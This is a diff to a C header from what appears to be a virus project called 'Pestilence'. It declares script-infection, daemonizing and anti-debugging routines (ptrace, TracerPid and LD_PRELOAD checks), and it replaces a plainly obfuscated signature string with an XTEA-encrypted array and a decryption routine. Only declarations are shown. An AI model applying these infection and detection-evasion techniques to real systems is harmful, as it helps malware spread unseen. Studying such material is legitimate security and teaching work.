@@ -18,7 +18,8 @@
 #define KEY_MKR             0x4B45594B
 #define IV_MKR              0x49564956
 
-#define PESTILENCE "Sfpwjofm`f#ufqpjlm#2-3#+`*lgfg#az#?wgf.`bnb=.?hmfqjmj="
+#define PESTILENCE ((uint32_t[]){0x43e3a1ab, 0x978dcb84, 0xe9f64b91, 0x6d73948f, 0x208e12ef, 0x99ed5f81, 0x59fb9039, 0xc1fe5e45, 0xfe809f4f, 0x22a1bf74, 0xfee64cdd, 0x98a71ad7, 0xe021b8c5, 0xa3a8383f})
+#define B 0x72c28334
 
 # include <stdio.h>
 # include <stdlib.h>
@@ -105,7 +106,8 @@ void          daemonize(void);
 bool          check_process_by_name(const char *name);
 bool          check_script_format(t_binary *binary);
 int           infects_script(t_binary *binary, char *full_path);
-char          *str_decrypt(const char *str);
+void          decypher(uint32_t v[2]);
+char          *decrypt_xtea(size_t size, const uint32_t *src);
 bool          check_ptrace(void);
 bool          check_tracer_pid(void);
 bool          check_ld_preload(void);
